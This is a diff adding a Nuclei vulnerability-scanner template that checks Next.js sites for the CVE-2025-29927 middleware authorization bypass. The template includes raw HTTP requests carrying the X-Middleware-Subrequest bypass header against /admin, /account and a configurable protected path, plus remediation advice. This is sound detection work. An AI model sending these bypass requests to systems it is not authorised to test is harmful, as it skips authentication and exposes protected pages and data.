@@ -1,0 +1,93 @@
+id: owasp-a01-nextjs-middleware-bypass
+
+info:
+  name: OWASP A01 - Next.js Middleware Authorization Bypass (CVE-2025-29927)
+  author: zerosec
+  severity: critical
+  description: |
+    Next.js 11.1.4 - 15.2.2 trusts the internal x-middleware-subrequest header, so a client can
+    skip middleware entirely, including middleware that enforces authentication.
+    For each candidate path (protected variable, /admin, /account) the template sends:
+    (1) a normal request, which must be redirected or denied (3xx/401/403); (2, 3) the same
+    request with the bypass header in the Next.js 15 and the src/ formats. A match needs a bypass
+    request to return 200, plus Next.js evidence (an x-middleware/x-nextjs header or /_next/ assets).
+    False-positive guard: paths that are not protected (already 200) never match, and non-Next.js
+    servers fail the fingerprint. Requests run in a fixed order so each triple is compared as a set.
+    Inspired by the CVE-2025-29927 research of zhero and Assetnote.
+  reference:
+    - https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw
+    - https://zhero-web-sec.github.io/research-and-things/nextjs-and-the-corrupt-middleware
+  classification:
+    cve-id: CVE-2025-29927
+    cwe-id: CWE-285
+  remediation: Upgrade to Next.js 12.3.5, 13.5.9, 14.2.25, 15.2.3 or later, or strip x-middleware-subrequest at the edge.
+  tags: owasp-a01,cve,cve2025,nextjs,auth-bypass
+  metadata:
+    usage: 'nuclei -t A01-nextjs-middleware-bypass.yaml -u https://target -var protected=/dashboard'
+
+variables:
+  protected: "/dashboard"
+  h15: "middleware:middleware:middleware:middleware:middleware"
+  hsrc: "src/middleware:src/middleware:src/middleware:src/middleware:src/middleware"
+
+http:
+  - raw:
+      - |
+        GET {{protected}} HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        GET {{protected}} HTTP/1.1
+        Host: {{Hostname}}
+        X-Middleware-Subrequest: {{h15}}
+
+      - |
+        GET {{protected}} HTTP/1.1
+        Host: {{Hostname}}
+        X-Middleware-Subrequest: {{hsrc}}
+
+      - |
+        GET /admin HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        GET /admin HTTP/1.1
+        Host: {{Hostname}}
+        X-Middleware-Subrequest: {{h15}}
+
+      - |
+        GET /admin HTTP/1.1
+        Host: {{Hostname}}
+        X-Middleware-Subrequest: {{hsrc}}
+
+      - |
+        GET /account HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        GET /account HTTP/1.1
+        Host: {{Hostname}}
+        X-Middleware-Subrequest: {{h15}}
+
+      - |
+        GET /account HTTP/1.1
+        Host: {{Hostname}}
+        X-Middleware-Subrequest: {{hsrc}}
+
+    req-condition: true
+    matchers-condition: or
+    matchers:
+      - type: dsl
+        name: protected-path
+        dsl:
+          - "((status_code_1 >= 300 && status_code_1 < 400) || status_code_1 == 401 || status_code_1 == 403) && (status_code_2 == 200 || status_code_3 == 200) && (contains(tolower(all_headers_1), 'x-middleware') || contains(tolower(all_headers_1), 'x-nextjs') || contains(body_2, '/_next/') || contains(body_3, '/_next/'))"
+
+      - type: dsl
+        name: admin
+        dsl:
+          - "((status_code_4 >= 300 && status_code_4 < 400) || status_code_4 == 401 || status_code_4 == 403) && (status_code_5 == 200 || status_code_6 == 200) && (contains(tolower(all_headers_4), 'x-middleware') || contains(tolower(all_headers_4), 'x-nextjs') || contains(body_5, '/_next/') || contains(body_6, '/_next/'))"
+
+      - type: dsl
+        name: account
+        dsl:
+          - "((status_code_7 >= 300 && status_code_7 < 400) || status_code_7 == 401 || status_code_7 == 403) && (status_code_8 == 200 || status_code_9 == 200) && (contains(tolower(all_headers_7), 'x-middleware') || contains(tolower(all_headers_7), 'x-nextjs') || contains(body_8, '/_next/') || contains(body_9, '/_next/'))"
